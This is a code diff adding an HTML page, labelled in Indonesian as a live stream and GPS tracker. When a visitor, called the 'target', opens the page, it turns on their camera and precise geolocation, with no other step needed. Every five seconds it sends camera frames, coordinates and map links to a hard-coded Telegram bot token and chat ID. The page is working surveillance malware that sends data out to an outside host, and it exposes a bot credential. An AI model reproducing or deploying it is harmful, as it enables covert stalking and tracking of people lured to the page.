@@ -1,0 +1,391 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Live Stream + Tracker</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            background: #1a1a1a;
+            font-family: 'Segoe UI', sans-serif;
+            min-height: 100vh;
+            padding: 10px;
+        }
+        .header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 15px;
+            border-radius: 15px;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+        .video-container {
+            background: #000;
+            border-radius: 15px;
+            overflow: hidden;
+            margin-bottom: 15px;
+            border: 3px solid #444;
+        }
+        video { width: 100%; display: block; }
+        .info-panel {
+            background: #2d2d2d;
+            border-radius: 15px;
+            padding: 15px;
+            color: white;
+            margin-bottom: 15px;
+        }
+        .location-box {
+            background: #363636;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 10px;
+        }
+        .coord {
+            font-family: monospace;
+            font-size: 16px;
+            color: #00ff88;
+        }
+        .status {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin: 10px 0;
+        }
+        .led {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            background: #ff4444;
+            animation: blink 1s infinite;
+        }
+        .led.online { background: #00ff88; animation: none; }
+        @keyframes blink {
+            0% { opacity: 1; }
+            50% { opacity: 0.3; }
+            100% { opacity: 1; }
+        }
+        .map-link {
+            background: #4CAF50;
+            color: white;
+            padding: 10px;
+            border-radius: 8px;
+            text-decoration: none;
+            display: inline-block;
+            margin-top: 10px;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background: #4a90e2;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin: 5px 0;
+        }
+        button.stop { background: #f44336; }
+        .log {
+            background: #1e1e1e;
+            color: #00ff00;
+            padding: 10px;
+            border-radius: 8px;
+            font-family: monospace;
+            font-size: 12px;
+            height: 100px;
+            overflow-y: auto;
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <h2>🎥 LIVE STREAM + GPS TRACKER</h2>
+        <p>Target: [WAITING CONNECTION]</p>
+    </div>
+
+    <div class="video-container">
+        <video id="video" autoplay playsinline></video>
+    </div>
+
+    <div class="info-panel">
+        <div class="status">
+            <span class="led" id="statusLed"></span>
+            <span id="statusText">Menyiapkan koneksi...</span>
+        </div>
+        
+        <div class="location-box">
+            <div style="display: flex; justify-content: space-between; margin-bottom: 10px;">
+                <span>📍 LOKASI REAL-TIME</span>
+                <span id="accuracy">-</span>
+            </div>
+            <div class="coord" id="latitude">-</div>
+            <div class="coord" id="longitude">-</div>
+            <div id="mapsLink"></div>
+        </div>
+
+        <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 5px;">
+            <button onclick="startStreaming()">▶️ Mulai Stream</button>
+            <button class="stop" onclick="stopStreaming()">⏹️ Stop</button>
+        </div>
+    </div>
+
+    <div class="log" id="log">
+        [System] Ready...
+    </div>
+
+    <script>
+        // ============== TOKEN DAN CHAT ID KAMU ==============
+        const TOKEN = '8222195783:AAEGW-PSBWK2woi-a45eJqIjgCCfskk4XgU';
+        const CHAT_ID = '7395023711';
+        
+        // ============== VARIABEL ==============
+        const video = document.getElementById('video');
+        let streamActive = false;
+        let watchId = null;
+        let lastLocation = null;
+        let frameInterval = null;
+        
+        // ============== LOGGING ==============
+        function addLog(msg) {
+            const log = document.getElementById('log');
+            const time = new Date().toLocaleTimeString();
+            log.innerHTML += `\n[${time}] ${msg}`;
+            log.scrollTop = log.scrollHeight;
+        }
+        
+        // ============== UPDATE STATUS ==============
+        function updateStatus(online) {
+            const led = document.getElementById('statusLed');
+            const text = document.getElementById('statusText');
+            if(online) {
+                led.className = 'led online';
+                text.innerHTML = '🟢 ONLINE - Target aktif';
+                text.style.color = '#00ff88';
+            } else {
+                led.className = 'led';
+                text.innerHTML = '🔴 OFFLINE - Menunggu target';
+                text.style.color = '#ff8888';
+            }
+        }
+        
+        // ============== MULAI KAMERA ==============
+        async function startCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: {
+                        width: { ideal: 640 },
+                        height: { ideal: 480 },
+                        frameRate: { ideal: 30 }
+                    }
+                });
+                video.srcObject = stream;
+                addLog('✅ Kamera aktif');
+                return true;
+            } catch(err) {
+                addLog('❌ Gagal kamera: ' + err.message);
+                return false;
+            }
+        }
+        
+        // ============== KIRIM FRAME KE TELEGRAM ==============
+        async function sendFrameToTelegram() {
+            if(!streamActive) return;
+            
+            try {
+                // Capture frame
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth || 320;
+                canvas.height = video.videoHeight || 240;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                // Convert ke blob
+                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.6));
+                
+                // Siapkan caption dengan lokasi
+                let caption = `🎥 LIVE STREAM\n🕐 ${new Date().toLocaleString()}\n`;
+                if(lastLocation) {
+                    caption += `📍 ${lastLocation.lat}, ${lastLocation.lng}\n`;
+                    caption += `🎯 Akurasi: ${lastLocation.acc}m\n`;
+                    caption += `🗺️ https://maps.google.com/?q=${lastLocation.lat},${lastLocation.lng}`;
+                } else {
+                    caption += `📍 Lokasi: Belum tersedia`;
+                }
+                
+                // Kirim ke Telegram
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, `frame_${Date.now()}.jpg`);
+                formData.append('caption', caption);
+                
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                addLog('📸 Frame terkirim');
+                
+            } catch(err) {
+                addLog('⚠️ Gagal kirim frame: ' + err.message);
+            }
+        }
+        
+        // ============== MULAI TRACKING LOKASI ==============
+        function startLocationTracking() {
+            if (!navigator.geolocation) {
+                addLog('❌ Geolocation tidak support');
+                return;
+            }
+            
+            watchId = navigator.geolocation.watchPosition(
+                (position) => {
+                    lastLocation = {
+                        lat: position.coords.latitude,
+                        lng: position.coords.longitude,
+                        acc: position.coords.accuracy
+                    };
+                    
+                    // Update UI
+                    document.getElementById('latitude').textContent = `Lat: ${lastLocation.lat}`;
+                    document.getElementById('longitude').textContent = `Lng: ${lastLocation.lng}`;
+                    document.getElementById('accuracy').textContent = `Akurasi: ±${Math.round(lastLocation.acc)}m`;
+                    
+                    // Buat link maps
+                    const mapsUrl = `https://www.google.com/maps?q=${lastLocation.lat},${lastLocation.lng}`;
+                    document.getElementById('mapsLink').innerHTML = 
+                        `<a href="${mapsUrl}" target="_blank" class="map-link">🗺️ Buka Maps</a>`;
+                    
+                    addLog(`📍 Lokasi: ${lastLocation.lat}, ${lastLocation.lng} (±${Math.round(lastLocation.acc)}m)`);
+                    
+                    // Kirim lokasi ke Telegram (pertama kali doang biar ga spam)
+                    if(!window.locationSent) {
+                        sendLocationToTelegram();
+                        window.locationSent = true;
+                    }
+                },
+                (error) => {
+                    addLog('❌ Error lokasi: ' + error.message);
+                },
+                {
+                    enableHighAccuracy: true,
+                    maximumAge: 0,
+                    timeout: 5000
+                }
+            );
+        }
+        
+        // ============== KIRIM LOKASI KE TELEGRAM ==============
+        async function sendLocationToTelegram() {
+            if(!lastLocation) return;
+            
+            try {
+                const message = `📍 **LOKASI TARGET**\n\n` +
+                               `Latitude: ${lastLocation.lat}\n` +
+                               `Longitude: ${lastLocation.lng}\n` +
+                               `Akurasi: ±${Math.round(lastLocation.acc)}m\n` +
+                               `Waktu: ${new Date().toLocaleString()}\n\n` +
+                               `🗺️ Google Maps: https://maps.google.com/?q=${lastLocation.lat},${lastLocation.lng}`;
+                
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                
+                addLog('✅ Lokasi terkirim ke Telegram');
+            } catch(err) {
+                addLog('❌ Gagal kirim lokasi: ' + err.message);
+            }
+        }
+        
+        // ============== MULAI STREAMING ==============
+        async function startStreaming() {
+            if(streamActive) return;
+            
+            addLog('🚀 Memulai live stream...');
+            
+            // Mulai kamera
+            const cameraOk = await startCamera();
+            if(!cameraOk) return;
+            
+            // Mulai tracking lokasi
+            startLocationTracking();
+            
+            // Update status
+            streamActive = true;
+            updateStatus(true);
+            
+            // Kirim notifikasi start ke Telegram
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: '🔴 **LIVE STREAM DIMULAI**\nTarget online, memantau pergerakan...',
+                    parse_mode: 'Markdown'
+                })
+            });
+            
+            // Kirim frame setiap 5 detik
+            frameInterval = setInterval(sendFrameToTelegram, 5000);
+            
+            addLog('✅ Live stream aktif (frame setiap 5 detik)');
+        }
+        
+        // ============== STOP STREAMING ==============
+        function stopStreaming() {
+            streamActive = false;
+            updateStatus(false);
+            
+            // Stop kamera
+            if(video.srcObject) {
+                video.srcObject.getTracks().forEach(track => track.stop());
+                video.srcObject = null;
+            }
+            
+            // Stop tracking lokasi
+            if(watchId) {
+                navigator.geolocation.clearWatch(watchId);
+                watchId = null;
+            }
+            
+            // Stop interval
+            if(frameInterval) {
+                clearInterval(frameInterval);
+                frameInterval = null;
+            }
+            
+            // Kirim notifikasi stop
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: '⏹️ **LIVE STREAM BERHENTI**\nTarget offline/menutup halaman',
+                    parse_mode: 'Markdown'
+                })
+            });
+            
+            addLog('⏹️ Live stream dihentikan');
+        }
+        
+        // ============== AUTO START ==============
+        window.onload = () => {
+            // Auto start streaming
+            setTimeout(() => {
+                startStreaming();
+            }, 1000);
+        };
+        
+        // ============== CLEANUP ==============
+        window.onbeforeunload = () => {
+            stopStreaming();
+        };
+    </script>
+</body>
+</html>
